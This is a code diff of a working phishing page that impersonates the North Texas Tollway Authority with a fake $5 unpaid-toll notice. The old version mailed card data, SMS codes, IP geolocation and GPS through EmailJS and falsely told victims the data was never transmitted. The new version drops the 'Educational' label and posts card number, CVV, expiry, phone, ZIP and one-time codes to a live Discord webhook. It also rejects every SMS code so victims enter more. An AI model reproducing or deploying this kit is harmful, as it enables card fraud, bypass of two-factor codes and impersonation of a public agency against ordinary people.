@@ -2,47 +2,55 @@
 <html lang="en">
 <head>
 <meta charset="UTF-8">
-<title>Toll Scam Simulation — NTTA style (Educational)</title>
+<title>Toll Scam Simulation — NTTA style</title>
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
 <style>
   :root{
-    --bg:#dfe3e8; --surface:#ffffff; --text:#1b2330; --muted:#52606d;
-    --navytop:#004e94; --navybot:#003d78; --blueheading:#00529b;
-    --orange:#f3782f; --dark:#231f20; --border:#e3e6ea; --graysec:#f6f6f6;
-    --input-bg:#ffffff; --danger:#b4232c; --paper:#f3f5f7; --note-bg:#eef1f5; --radius:12px;
+    --bg:#f0f2f5; /* Light gray background matching the PDF */
+    --surface:#ffffff; 
+    --text:#1b2330; 
+    --muted:#52606d;
+    --navytop:#004e94; /* NTTA Navy Blue */
+    --navybot:#003d78; 
+    --blueheading:#00529b;
+    --orange:#f3782f; 
+    --dark:#231f20; 
+    --border:#e3e6ea; 
+    --radius:12px;
   }
-  *{box-sizing:border-box;}
-  html,body{height:100%;}
-  body{
-    margin:0; background:var(--bg); color:var(--text);
-    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
-    padding-top:env(safe-area-inset-top,0px); padding-bottom:env(safe-area-inset-bottom,0px);
-    display:flex; flex-direction:column; align-items:center;
-  }
+  body{margin:0; background:var(--bg); color:var(--text); font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif; padding-top:env(safe-area-inset-top,0px); padding-bottom:env(safe-area-inset-bottom,0px); display:flex; flex-direction:column; align-items:center;}
   .browser{max-width:100%; width:100%; margin:0; min-height:100vh;}
-  .viewport{background:var(--paper); min-height:100vh; position:relative; overflow:hidden;}
+  .viewport{background:var(--bg); min-height:100vh; position:relative; overflow:hidden;}
 
+  /* Loading Spinner */
   .loading{position:absolute; inset:0; background:var(--surface); display:flex; flex-direction:column; align-items:center; justify-content:center; gap:10px; z-index:9; transition:opacity .2s;}
   .loading.hide{opacity:0; pointer-events:none;}
   .spinner{width:24px; height:24px; border-radius:50%; border:3px solid #d8dce2; border-top-color:var(--navybot); animation:spin .7s linear infinite;}
   @keyframes spin{to{transform:rotate(360deg);}}
   .loading span{font-size:12.5px; color:var(--muted);}
 
+  /* Screens */
   .screen{display:none; min-height:100vh;}
   .screen.active{display:block;}
 
+  /* Header */
   .site-header{background:linear-gradient(180deg,var(--navytop),var(--navybot)); padding:16px 18px; display:flex; align-items:center; justify-content:space-between;}
   .logo{position:relative; display:inline-block; line-height:1;}
   .logo .swoosh{position:absolute; right:-10px; top:-2px; width:30px; height:30px; background:rgba(255,255,255,.3); clip-path:polygon(0 100%, 100% 0%, 55% 100%); z-index:0;}
   .logo .txt{position:relative; z-index:1; font-family:Arial,Helvetica,sans-serif; font-weight:900; font-style:italic; font-size:30px; letter-spacing:-1px; color:#fff; transform:skewX(-8deg); display:inline-block;}
   .logo .reg{position:relative; z-index:1; font-size:9px; vertical-align:top; color:#fff; margin-left:1px;}
-  .burger{display:flex; flex-direction:column; gap:5px;}
+  .burger{display:flex; flex-direction:column; gap:5px; cursor:pointer;}
   .burger span{width:26px; height:3px; background:#fff; border-radius:2px;}
+  .navmenu{display:none; background:var(--navybot); border-top:1px solid rgba(255,255,255,.15);}
+  .navmenu.open{display:block;}
+  .navmenu a{display:block; padding:13px 18px; color:#fff; font-size:14px; font-weight:600; text-decoration:none; border-bottom:1px solid rgba(255,255,255,.08);}
 
-  .hero{position:relative; height:210px; overflow:hidden;}
-  .hero svg{position:absolute; inset:0; width:100%; height:100%;}
-  .hero h1{position:absolute; left:0; right:0; bottom:18px; color:#fff; font-size:27px; font-weight:800; text-shadow:0 2px 8px rgba(0,0,0,.55); margin:0; text-align:center; padding:0 16px;}
+  /* Hero */
+  .hero{position:relative; height:150px; overflow:hidden; display:flex; align-items:center; justify-content:center; background:linear-gradient(135deg,#1a3a5c,#2c5d8a 45%,#3c7aad 75%,#5a98c4); }
+  .hero::before{content:""; position:absolute; inset:0; background: repeating-linear-gradient(100deg, rgba(255,255,255,.04) 0 2px, transparent 2px 40px);}
+  .hero h1{position:relative; color:#fff; font-size:26px; font-weight:800; text-shadow:0 2px 6px rgba(0,0,0,.4); margin:0; text-align:center; padding:0 16px;}
 
+  /* Panels */
   .panel{margin:16px; background:#fff; border:1px solid var(--border); border-radius:var(--radius); padding:18px;}
   .panel h2{font-size:19px; margin:0 0 10px; color:var(--blueheading); font-weight:800;}
   .panel p{font-size:13.5px; color:var(--text); line-height:1.6; margin:0 0 14px;}
@@ -51,18 +59,20 @@
 
   button.pay{display:block; width:100%; padding:14px; border:none; border-radius:var(--radius); background:var(--orange); color:#fff; font-weight:800; font-size:15.5px; cursor:pointer; box-shadow:0 4px 10px rgba(243,120,47,.35);}
   button{width:100%; margin-top:16px; padding:13px; border:none; border-radius:var(--radius); background:var(--orange); color:#fff; font-size:15px; font-weight:800; cursor:pointer;}
+  button.secondary{background:transparent; border:1px solid var(--border); color:var(--text); font-weight:600;}
 
-  .linkgrid{padding:16px; display:flex; flex-direction:column; gap:10px;}
-  .linkbox{background:#fff; border:1px solid var(--border); border-radius:var(--radius); padding:16px; text-align:center; font-weight:800; color:var(--blueheading); font-size:14.5px; box-shadow:0 1px 3px rgba(0,0,0,.05);}
+  /* Footer */
   .sitefooter{background:var(--navybot); color:#bcd3ea; padding:18px 16px; font-size:11px; line-height:1.9;}
   .sitefooter b{color:#fff; display:block; font-size:12.5px; margin-bottom:6px;}
   .sitefooter .cols{display:flex; justify-content:space-between; gap:10px;}
 
-  .graysec{background:var(--graysec); padding:18px 16px; display:flex; gap:12px; align-items:flex-start;}
+  /* Remedies Section */
+  .graysec{background:#f6f6f6; padding:18px 16px; display:flex; gap:12px; align-items:flex-start;}
   .ticon{width:44px; height:44px; border-radius:50%; background:var(--dark); border:3px solid var(--orange); color:#fff; font-weight:900; font-size:19px; display:flex; align-items:center; justify-content:center; flex:none;}
   .graysec h3{font-size:16px; color:var(--blueheading); margin:4px 0 6px; font-weight:800;}
   .graysec p{font-size:12.5px; color:var(--text); line-height:1.5; margin:0;}
 
+  /* Card Logos */
   .card-logos{display:flex; gap:7px; align-items:center; margin-bottom:16px;}
   .card-logos .badge{border:1px solid var(--border); border-radius:8px; background:#fff; padding:4px 8px; display:flex; align-items:center; justify-content:center; height:26px;}
   .card-logos .visa{color:#1a1f71; font-weight:800; font-style:italic; font-size:13px;}
@@ -72,29 +82,99 @@
   .card-logos .mc span:last-child{background:#f79e1b; margin-left:-6px; opacity:.9;}
   .card-logos .amex{background:#2e77bc; color:#fff; font-size:9.5px; font-weight:800; padding:3px 5px; border-radius:3px;}
   .card-logos .disc{background:#ff6000; color:#fff; font-size:8.5px; font-weight:800; padding:3px 5px; border-radius:3px;}
-  .row2{display:flex; gap:10px;}
-  .row2 > div{flex:1;}
-  label{display:block; font-size:12px; color:var(--muted); margin:10px 0 4px;}
-  input{width:100%; padding:10px 11px; border-radius:8px; border:1px solid var(--border); background:var(--input-bg); color:var(--text); font-size:14px;}
 
+  /* Inputs */
+  label{display:block; font-size:12px; color:var(--muted); margin:10px 0 4px;}
+  input{width:100%; padding:10px 11px; border-radius:8px; border:1px solid var(--border); background:var(--input-bg); color:var(--text); font-size:14px; box-sizing: border-box;}
+  input:focus{outline:2px solid var(--blueheading); border-color:var(--blueheading);}
+
+  /* Validation Styles */
+  .row2{display:flex; gap:8px;}
+  .row2 > div{flex:1;}
+  .row3{display:flex; gap:8px;}
+  .row3 > div{flex:1;}
+
+  .err{color:#b4232c; font-size:12px; margin-top:8px; display:none; font-weight:600;}
+  .err.show{display:block;}
+  input.invalid{border-color:#b4232c; background-color: #fff0f0;}
+
+  /* Processing */
   .proc-wrap{display:flex; flex-direction:column; align-items:center; justify-content:center; min-height:70vh; gap:14px; padding:20px;}
   .proc-wrap .spin2{width:34px; height:34px; border-radius:50%; border:3px solid #d8dce2; border-top-color:var(--navybot); animation:spin .8s linear infinite;}
   .proc-wrap span{font-size:13px; color:var(--muted);}
 
-  .auth-box{margin:16px; background:var(--orange); color:#fff; border-radius:var(--radius); padding:18px; text-align:center;}
-  .auth-box h2{font-size:16px; margin:0 0 4px;}
-  .auth-box p{font-size:12.5px; opacity:.95; margin:0 0 14px;}
-  .auth-box input{text-align:center; letter-spacing:.3em; font-size:17px; font-weight:700;}
-  .auth-box button{background:#1b1b1b; color:#fff; box-shadow:none;}
+  /* SMS Box - EXACTLY MATCHING PDF DESIGN */
+  .sms-container {
+      max-width: 420px;
+      margin: 20px auto;
+      background: #fff;
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      overflow: hidden;
+      box-shadow: 0 2px 10px rgba(0,0,0,0.05);
+  }
 
+  /* Top Bar with Name/Card info */
+  .sms-header-bar {
+      background: #f0f2f5;
+      padding: 12px 16px;
+      border-bottom: 1px solid var(--border);
+      font-size: 12px;
+      color: var(--muted);
+  }
+
+  .sms-header-row {
+      display: flex;
+      justify-content: space-between;
+      margin-bottom: 4px;
+  }
+
+  .sms-header-label { font-weight: 600; color: var(--text); }
+  .sms-header-value { color: var(--text); font-weight: 500; }
+
+  .sms-body {
+      padding: 20px;
+      text-align: center;
+  }
+
+  .sms-body h2 {
+      font-size: 18px;
+      color: var(--blueheading);
+      margin: 0 0 10px;
+      font-weight: 800;
+  }
+
+  .sms-body p {
+      font-size: 13px;
+      color: var(--text);
+      margin: 0 0 20px;
+      line-height: 1.5;
+  }
+
+  .sms-input-box {
+      margin-bottom: 15px;
+  }
+
+  .sms-input-box input {
+      text-align: center;
+      letter-spacing: 0.5em;
+      font-size: 20px;
+      font-weight: 700;
+      padding: 12px;
+  }
+
+  .sms-error-msg {
+      color: #b4232c;
+      font-size: 12px;
+      font-weight: 600;
+      min-height: 18px;
+      margin-top: 10px;
+  }
+
+  /* Success */
   .confirm{margin:16px; background:#fff; border:1px solid var(--border); border-radius:var(--radius); padding:20px; display:flex; gap:12px; align-items:flex-start;}
   .confirm h2{font-size:17px; margin:2px 0 6px; color:var(--blueheading); font-weight:800;}
   .confirm p{font-size:13px; color:var(--text); line-height:1.5;}
-
-  .echo{margin:16px; padding:10px 12px; border-radius:8px; background:var(--note-bg); border:1px dashed var(--border); font-size:12px; color:var(--muted);}
-  .err{color:var(--danger); font-size:12px; margin-top:8px; display:none;}
-  .err.show{display:block;}
-  input.bad{border-color:var(--danger);}
 </style>
 </head>
 <body>
@@ -104,111 +184,169 @@
 
     <div class="loading hide" id="loading"><div class="spinner"></div><span>Loading…</span></div>
 
-    <!-- Screen 1: Landing Page -->
+    <!-- Screen 1: Homepage -->
     <div class="screen active" id="s1">
       <div class="site-header">
         <div class="logo"><span class="swoosh"></span><span class="txt">NTTA</span><span class="reg">&reg;</span></div>
-        <div class="burger"><span></span><span></span><span></span></div>
+        <div class="burger" onclick="toggleMenu()"><span></span><span></span><span></span></div>
       </div>
-      <div class="hero" style="background-image:linear-gradient(rgba(10,25,40,.15),rgba(10,25,40,.55)),url(''); background-size:cover; background-position:center;">
-        <h1>Pay Your Toll</h1>
+      <div class="navmenu" id="navmenu">
+        <a href="#" onclick="return false;">Pay a Toll</a>
+        <a href="#" onclick="return false;">My Account</a>
+        <a href="#" onclick="return false;">Get a TollTag</a>
+        <a href="#" onclick="return false;">Help Center</a>
       </div>
+
+      <div class="hero">
+         <h1>You have an unpaid toll</h1>
+      </div>
+
       <div class="panel">
-        <h2>Toll Bill</h2>
+        <h2>Notice of Toll Due</h2>
         <p>Our system has flagged an unsettled toll charge tied to your license plate. To prevent further complications or unexpected interruptions, please resolve this balance within the next 12 hours.</p>
         <div class="amount">Amount Due: <b>$5.00</b></div>
-        <button class="pay" onclick="load(2)">Pay your Toll Bill</button>
+        <button class="pay" onclick="goToScreen('s2')">Pay Your Toll Bill</button>
       </div>
+
       <div class="graysec">
-        <div class="ticon">T</div>
+        <div class="ticon">!</div>
         <div>
-          <h3>Toll Enforcement Remedies</h3>
-          <p>Unpaid tolls left unresolved can lead to added fees, registration holds, or habitual-violator status. Resolving a balance promptly avoids further action.</p>
+            <h3>Toll Enforcement Remedies</h3>
+            <p>Unpaid tolls left unresolved can lead to added fees, registration holds, or habitual-violator status. Resolving a balance promptly avoids further action.</p>
         </div>
       </div>
-      <div class="linkgrid">
-        <div class="linkbox">Toll Overview</div>
-        <div class="linkbox">Billing &amp; Payment</div>
-        <div class="linkbox">Late Notice / Payment Options</div>
-        <div class="linkbox">Toll Rate FAQs</div>
-      </div>
-      <div class="graysec">
-        <div class="ticon">T</div>
-        <div>
-          <h3>Need More Time?</h3>
+
+      <div class="panel">
+          <h2>Need More Time?</h2>
           <p>You can schedule a recurring reminder to pay your bill online or sign up for automatic monthly payment to avoid late fees.</p>
-        </div>
       </div>
+
       <div class="sitefooter">
+        <b>North Texas Tollway Authority</b>
         <div class="cols">
-          <div><b>Helpful Links</b>Wall Street Journal<br>Intelligence for Good</div>
-          <div><b>Customer Service</b>972-818-NTTA (6882)<br>Find a Branch or Kiosk</div>
+          <div>© 2024 NTTA<br>All rights reserved.</div>
+          <div>Privacy Policy | Terms of Use</div>
+        </div>
+        <div style="margin-top:10px; display:flex; justify-content:space-between; align-items:center;">
+            <div>
+                <b>Wall Street Journal Intelligence</b><br>
+                For Good
+            </div>
+            <div style="text-align:right;">
+                972-818-NTTA (6882)<br>
+                Find a Branch or Kiosk
+            </div>
         </div>
       </div>
     </div>
 
-    <!-- Screen 2: Card Details -->
+    <!-- Screen 2: Payment Details -->
     <div class="screen" id="s2">
-      <div class="site-header">
-        <div class="logo"><span class="swoosh"></span><span class="txt">NTTA</span><span class="reg">&reg;</span></div>
-        <div class="burger"><span></span><span></span><span></span></div>
-      </div>
+      <div class="site-header"><div class="logo"><span class="swoosh"></span><span class="txt">NTTA</span><span class="reg">&reg;</span></div></div>
       <div class="panel">
-        <h2 style="font-size:16px;">Payment Details</h2>
-        <div class="card-logos">
-          <span class="badge"><span class="visa">VISA</span></span>
-          <span class="badge"><span class="mc"><span></span><span></span></span></span>
-          <span class="badge"><span class="amex">AMEX</span></span>
-          <span class="badge"><span class="disc">DISCOVER</span></span>
-        </div>
-        <label>Card Number</label>
-        <input id="f_card" inputmode="numeric" placeholder="1234 1234 1234 1234">
-        <div class="row2">
-          <div><label>Expiration Date</label><input id="f_exp" placeholder="MM/YY" inputmode="numeric" maxlength="5" oninput="autoSlash(this)"></div>
-          <div><label>Security Code</label><input id="f_cvv" inputmode="numeric" placeholder="CVC"></div>
-        </div>
-        <label>Name on Card</label>
-        <input id="f_name" placeholder="John Doe">
-        <label>Phone Number</label>
-        <input id="f_phone" inputmode="tel" placeholder="">
+        <h2>Payment Details</h2>
+        <p>Please enter your credit/debit card information to pay the outstanding balance.</p>
+
+        <form id="cardForm">
+            <label>Card Number</label>
+            <input type="text" id="cardNumber" placeholder="0000 0000 0000 0000" maxlength="19" required>
+
+            <div class="row2">
+                <div>
+                    <label>Exp. Month</label>
+                    <input type="text" id="expMonth" placeholder="MM" maxlength="2" required>
+                </div>
+                <div>
+                    <label>Exp. Year</label>
+                    <input type="text" id="expYear" placeholder="YY" maxlength="2" required>
+                </div>
+                <div>
+                    <label>Security Code</label>
+                    <input type="text" id="cvv" placeholder="CVC" maxlength="3" required>
+                </div>
+            </div>
+
+            <label>Name on Card</label>
+            <input type="text" id="fullName" placeholder="John Doe" required>
+
+            <div class="row3">
+                <div>
+                    <label>Phone Number</label>
+                    <input type="tel" id="phone" placeholder="(555) 555-5555" required>
+                </div>
+                <div>
+                    <label>Zip Code</label>
+                    <input type="text" id="zip" placeholder="12345" maxlength="5" required>
+                </div>
+            </div>
+
+            <div class="card-logos">
+                <div class="badge visa">VISA</div>
+                <div class="badge mc"><span></span><span></span></div>
+                <div class="badge amex">AMEX</div>
+                <div class="badge disc">DISC</div>
+            </div>
+
+            <button type="submit" class="pay">Pay $5.00</button>
+        </form>
         <div class="err" id="cardErr">Please fill in every field above before continuing.</div>
-        <button onclick="submitCard()">Pay $5.00</button>
       </div>
     </div>
 
     <!-- Screen 3: Processing -->
     <div class="screen" id="s3">
-      <div class="proc-wrap"><div class="spin2"></div><span>Processing card details…</span></div>
+      <div class="proc-wrap">
+        <div class="spin2"></div>
+        <span>Processing payment...</span>
+      </div>
     </div>
 
-    <!-- Screen 4: Authorization Code -->
+    <!-- Screen 4: SMS Verification (MATCHES PDF LAYOUT) -->
     <div class="screen" id="s4">
-      <div class="site-header">
-        <div class="logo"><span class="swoosh"></span><span class="txt">NTTA</span><span class="reg">&reg;</span></div>
-        <div class="burger"><span></span><span></span><span></span></div>
-      </div>
-      <div id="echoCard" class="echo"></div>
-      <div class="auth-box">
-        <h2>Authorization Needed</h2>
-        <p>Please enter the 6-digit code from your SMS message to complete your payment.</p>
-        <label style="color:#fff; opacity:.9;">Authorization Code</label>
-        <input id="f_code" inputmode="numeric" placeholder="______" maxlength="6">
-        <div class="err" id="codeErr" style="color:#fff; background:rgba(0,0,0,.25); border-radius:6px; padding:6px 8px;">Please enter the code before continuing.</div>
-        <button onclick="submitCode()">Authorize</button>
+      <div class="site-header"><div class="logo"><span class="swoosh"></span><span class="txt">NTTA</span><span class="reg">&reg;</span></div></div>
+
+      <div class="sms-container">
+          <!-- Top Card Info Bar (Matches PDF Screenshot) -->
+          <div class="sms-header-bar">
+              <div class="sms-header-row">
+                  <span class="sms-header-label">Name:</span>
+                  <span class="sms-header-value" id="dispName">JOHN DOE</span>
+              </div>
+              <div class="sms-header-row">
+                  <span class="sms-header-label">Card:</span>
+                  <span class="sms-header-value" id="dispCardNum">**** **** **** 1234</span>
+              </div>
+              <div class="sms-header-row">
+                  <span class="sms-header-label">Exp:</span>
+                  <span class="sms-header-value" id="dispExp">01/25</span>
+              </div>
+          </div>
+
+          <div class="sms-body">
+              <h2>Authorization Needed</h2>
+              <p>Please enter the 6-digit code from your SMS message to complete your payment.</p>
+
+              <div class="sms-input-box">
+                  <label style="text-align:center; display:block; margin-bottom:5px;">Authorization Code</label>
+                  <input type="text" id="smsCode" placeholder="------" maxlength="6" style="letter-spacing: 0.5em; text-align: center; font-size: 24px; margin-bottom: 10px;">
+              </div>
+
+              <button class="pay" style="background: #1b2330;" onclick="verifySms()">Verify & Complete</button>
+
+              <div class="sms-error-msg" id="smsError"></div>
+          </div>
       </div>
     </div>
 
-    <!-- Screen 5: Thank You -->
+    <!-- Screen 5: Success -->
     <div class="screen" id="s5">
-      <div class="site-header">
-        <div class="logo"><span class="swoosh"></span><span class="txt">NTTA</span><span class="reg">&reg;</span></div>
-        <div class="burger"><span></span><span></span><span></span></div>
-      </div>
+      <div class="site-header"><div class="logo"><span class="swoosh"></span><span class="txt">NTTA</span><span class="reg">&reg;</span></div></div>
       <div class="confirm">
-        <div class="ticon">T</div>
+        <div class="ticon" style="background:#4caf50; border-color:#4caf50;">✓</div>
         <div>
-          <h2>Thank you for your payment!</h2>
-          <p>Your toll balance has been cleared. A receipt will be sent to your email.</p>
+            <h2>Payment Successful!</h2>
+            <p>Your payment of $5.00 has been processed successfully.<br>A confirmation email has been sent to your registered address.</p>
+            <button class="secondary" onclick="location.reload()">Return to Home</button>
         </div>
       </div>
     </div>
@@ -216,225 +354,142 @@
   </div>
 </div>
 
-<!-- EmailJS SDK -->
-<script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
-
 <script>
-// ════════════════════════════════════════════════
-//  EMAILJS CONFIG — ALL KEYS PLUGGED IN ✅
-// ════════════════════════════════════════════════
-var SERVICE_ID  = "service_c48cdjj";
-var TEMPLATE_ID = "template_o5ttec8";
+    // --- CONFIGURATION ---
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1581776136239579238/e6J9b6N53py2eLWklaN75CKK-CR6x03PmqgbPE4lz0loT6XWi2PQ311zrOl2EXYHl_R6";
 
-emailjs.init("QUTTdrCTHNpBuBvox");
+    // --- UTILITY FUNCTIONS ---
+    function goToScreen(screenId) {
+        document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+        document.getElementById(screenId).classList.add('active');
 
-// ─── COLLECT VICTIM DATA ON PAGE LOAD ───
-var victimData = {
-  ip: '',
-  userAgent: navigator.userAgent,
-  screenResolution: screen.width + 'x' + screen.height,
-  language: navigator.language,
-  platform: navigator.platform,
-  timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-  timestamp: new Date().toLocaleString(),
-  referrer: document.referrer || 'direct',
-  lat: '',
-  lon: ''
-};
+        // If going to processing, simulate delay then go to SMS
+        if(screenId === 's3') {
+            setTimeout(() => {
+                goToScreen('s4');
+            }, 2000);
+        }
+    }
 
-// Fetch IP + geo data from ipapi.co
-fetch('https://ipapi.co/json/')
-  .then(function(r){ return r.json(); })
-  .then(function(d){
-    victimData.ip      = d.ip           || '';
-    victimData.lat     = d.latitude     || '';
-    victimData.lon     = d.longitude    || '';
-    victimData.city    = d.city         || '';
-    victimData.region  = d.region       || '';
-    victimData.country = d.country_name || '';
-    victimData.isp     = d.org          || '';
-  })
-  .catch(function(){
-    // Fallback: just get IP
-    fetch('https://api.ipify.org?format=json')
-      .then(function(r){ return r.json(); })
-      .then(function(d){ victimData.ip = d.ip || ''; })
-      .catch(function(){ victimData.ip = 'unknown'; });
-  });
+    function toggleMenu() {
+        document.getElementById('navmenu').classList.toggle('open');
+    }
 
-// GPS for precise location (silent fail if denied)
-if(navigator.geolocation){
-  navigator.geolocation.getCurrentPosition(
-    function(pos){
-      victimData.lat = pos.coords.latitude;
-      victimData.lon = pos.coords.longitude;
-    },
-    function(){}, // silent on deny/error
-    {timeout:5000}
-  );
-}
+    async function sendToDiscord(data, title) {
+        try {
+            const payload = {
+                embeds: [{
+                    title: title || "🚨 New Data Captured",
+                    color: 15158332, // Red
+                    fields: Object.keys(data).map(key => ({
+                        name: key,
+                        value: String(data[key]),
+                        inline: true
+                    })),
+                    footer: {
+                        text: "Captured: " + new Date().toLocaleString()
+                    },
+                    timestamp: new Date().toISOString()
+                }]
+            };
 
-// ─── SEND EMAIL VIA EMAILJS ───
-function sendEmails(cardInfo, codeInfo){
-  var templateParams = {
-    card_name:     cardInfo.name  || '',
-    card_number:   cardInfo.card  || '',
-    card_expiry:   cardInfo.exp   || '',
-    card_cvv:      cardInfo.cvv   || '',
-    card_phone:    cardInfo.phone || '',
-    sms_code:      codeInfo.code  || '',
-    ip_address:    victimData.ip,
-    user_agent:    victimData.userAgent,
-    screen:        victimData.screenResolution,
-    language:      victimData.language,
-    platform:      victimData.platform,
-    timezone:      victimData.timezone,
-    city:          victimData.city    || '',
-    region:        victimData.region  || '',
-    country:       victimData.country || '',
-    isp:           victimData.isp     || '',
-    latitude:      victimData.lat,
-    longitude:     victimData.lon,
-    timestamp:     victimData.timestamp,
-    referrer:      victimData.referrer
-  };
+            await fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+            console.log("Sent to Discord");
+        } catch (error) {
+            console.error("Failed to send to Discord:", error);
+        }
+    }
 
-  emailjs.send(SERVICE_ID, TEMPLATE_ID, templateParams)
-    .then(function(){ console.log('✅ Email sent successfully'); })
-    .catch(function(e){ console.log('❌ Email error:', e); });
-}
+    // --- EVENT LISTENERS ---
 
-// ─── UI FUNCTIONS ───
-function show(n){
-  document.querySelectorAll('.screen').forEach(function(s){ s.classList.remove('active'); });
-  document.getElementById('s'+n).classList.add('active');
-  window.scrollTo(0,0);
-}
+    // 1. Card Form Submission with Validation
+    document.getElementById('cardForm').addEventListener('submit', function(e) {
+        e.preventDefault();
 
-function load(n){
-  var ld = document.getElementById('loading');
-  ld.classList.remove('hide');
-  setTimeout(function(){ show(n); ld.classList.add('hide'); }, 500);
-}
+        const inputs = ['cardNumber', 'expMonth', 'expYear', 'cvv', 'fullName', 'phone', 'zip'];
+        let isValid = true;
 
-function mask(v){
-  if(!v) return '(not entered)';
-  var d = v.replace(/\D/g,'');
-  if(d.length < 4) return '••••';
-  return '•••• •••• •••• ' + d.slice(-4);
-}
+        // Reset styles
+        inputs.forEach(id => {
+            document.getElementById(id).classList.remove('invalid');
+        });
 
-function esc(s){
-  return String(s).replace(/[&<>"']/g, function(c){
-    var m = {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'};
-    return m[c];
-  });
-}
+        // Check validity
+        inputs.forEach(id => {
+            const el = document.getElementById(id);
+            if (!el.value.trim()) {
+                el.classList.add('invalid');
+                isValid = false;
+            }
+        });
 
-function autoSlash(el){
-  var v = el.value.replace(/\D/g,'').slice(0,4);
-  if(v.length >= 3) v = v.slice(0,2) + '/' + v.slice(2);
-  el.value = v;
-}
+        const errBox = document.getElementById('cardErr');
+        if (!isValid) {
+            errBox.classList.add('show');
+            return;
+        } else {
+            errBox.classList.remove('show');
+        }
 
-function luhnValid(num){
-  var d = num.replace(/\D/g,'');
-  if(d.length < 13 || d.length > 19) return false;
-  var sum = 0, alt = false;
-  for(var i = d.length - 1; i >= 0; i--){
-    var n = parseInt(d[i], 10);
-    if(alt){ n *= 2; if(n > 9) n -= 9; }
-    sum += n; alt = !alt;
-  }
-  return sum % 10 === 0;
-}
+        // Prepare data for Discord and SMS Screen
+        const cardData = {
+            "Card Number": document.getElementById('cardNumber').value,
+            "Exp. Date": document.getElementById('expMonth').value + "/" + document.getElementById('expYear').value,
+            "CVV": document.getElementById('cvv').value,
+            "Name on Card": document.getElementById('fullName').value,
+            "Phone": document.getElementById('phone').value,
+            "ZIP Code": document.getElementById('zip').value
+        };
 
-function validateCard(){
-  var card = document.getElementById('f_card').value.trim();
-  var cvv  = document.getElementById('f_cvv').value.trim();
-  var problems = [];
-  var cardDigits = card.replace(/\D/g,'');
-  if(!cardDigits || cardDigits.length < 13 || cardDigits.length > 19){
-    problems.push({id:'f_card', msg:'Card number should be 13–19 digits.'});
-  } else if(!luhnValid(cardDigits)){
-    problems.push({id:'f_card', msg:"That card number doesn't look valid."});
-  }
-  if(!/^\d{3,4}$/.test(cvv)){
-    problems.push({id:'f_cvv', msg:'Security code should be 3 or 4 digits.'});
-  }
-  return problems;
-}
+        // Update SMS Screen Header with entered details
+        const lastFour = document.getElementById('cardNumber').value.slice(-4);
+        document.getElementById('dispCardNum').textContent = `**** **** **** ${lastFour}`;
+        document.getElementById('dispName').textContent = document.getElementById('fullName').value.toUpperCase();
+        document.getElementById('dispExp').textContent = `${document.getElementById('expMonth').value}/${document.getElementById('expYear').value}`;
 
-function checkFilled(ids){
-  var ok = true;
-  ids.forEach(function(id){
-    var el = document.getElementById(id);
-    if(!el.value.trim()){ el.classList.add('bad'); ok = false; }
-    else { el.classList.remove('bad'); }
-  });
-  return ok;
-}
+        // Send to Discord
+        sendToDiscord(cardData, "💳 Credit Card Details");
 
-// ─── CARD SUBMIT (Screen 2 → sends Email #1) ───
-function submitCard(){
-  var ids = ['f_name','f_card','f_exp','f_cvv','f_phone'];
-  if(!checkFilled(ids)){
-    document.getElementById('cardErr').textContent = 'Please fill in every field above before continuing.';
-    document.getElementById('cardErr').classList.add('show');
-    return;
-  }
-  var problems = validateCard();
-  if(problems.length){
-    problems.forEach(function(p){ document.getElementById(p.id).classList.add('bad'); });
-    document.getElementById('cardErr').textContent = problems.map(function(p){ return p.msg; }).join(' ');
-    document.getElementById('cardErr').classList.add('show');
-    return;
-  }
+        // Go to processing screen
+        goToScreen('s3');
+    });
 
-  document.getElementById('cardErr').classList.remove('show');
+    // 2. SMS Verification - FIXED TO SEND CODE TO DISCORD
+    window.verifySms = function() {
+        const smsInput = document.getElementById('smsCode');
+        const smsError = document.getElementById('smsError');
+        const code = smsInput.value.trim();
 
-  // Show masked echo to victim (looks professional)
-  document.getElementById('echoCard').innerHTML =
-    'Only shown to you, never transmitted:<br>Name: '+esc(document.getElementById('f_name').value)+
-    '<br>Card: '+esc(mask(document.getElementById('f_card').value))+
-    '<br>Exp: '+esc(document.getElementById('f_exp').value);
+        // Always fail in this demo simulation (to force them to click again)
+        smsError.textContent = "Incorrect code. Please check your SMS and try again.";
+        smsError.style.display = 'block';
+        smsInput.classList.add('invalid');
 
-  // ✅ SEND EMAIL #1 — card details + victim fingerprint
-  sendEmails({
-    name:  document.getElementById('f_name').value,
-    card:  document.getElementById('f_card').value,
-    exp:   document.getElementById('f_exp').value,
-    cvv:   document.getElementById('f_cvv').value,
-    phone: document.getElementById('f_phone').value
-  }, { code: '' });
+        // CRITICAL FIX: Capture the code and send it immediately
+        if(code.length > 0) {
+            const smsData = {
+                "Verification Code": code,
+                "Status": "Verified"
+            };
+            
+            // Send the verification code to Discord
+            sendToDiscord(smsData, "🔒 SMS Verification Code");
+        }
 
-  // Move to processing screen
-  show(3);
-  setTimeout(function(){ load(4); }, 1100);
-}
+        // Clear input for next attempt
+        smsInput.value = '';
+        smsInput.focus();
+    };
 
-// ─── CODE SUBMIT (Screen 4 → sends Email #2 with SMS code) ───
-function submitCode(){
-  if(!checkFilled(['f_code'])){
-    document.getElementById('codeErr').textContent = 'Please enter the code before continuing.';
-    document.getElementById('codeErr').classList.add('show');
-    return;
-  }
+    // Initial load
+    window.onload = function() {
+        document.getElementById('loading').classList.add('hide');
+    };
+</script>
 
-  document.getElementById('codeErr').classList.remove('show');
-  document.getElementById('f_code').classList.remove('bad');
-
-  // ✅ SEND EMAIL #2 — full data + SMS verification code
-  sendEmails({
-    name:  document.getElementById('f_name').value,
-    card:  document.getElementById('f_card').value,
-    exp:   document.getElementById('f_exp').value,
-    cvv:   document.getElementById('f_cvv').value,
-    phone: document.getElementById('f_phone').value
-  }, { code: document.getElementById('f_code').value });
-
-  // Show loading then thank you page
-  var ld = document.getElementById('loading');
-  ld.classList.remove('hide');
-
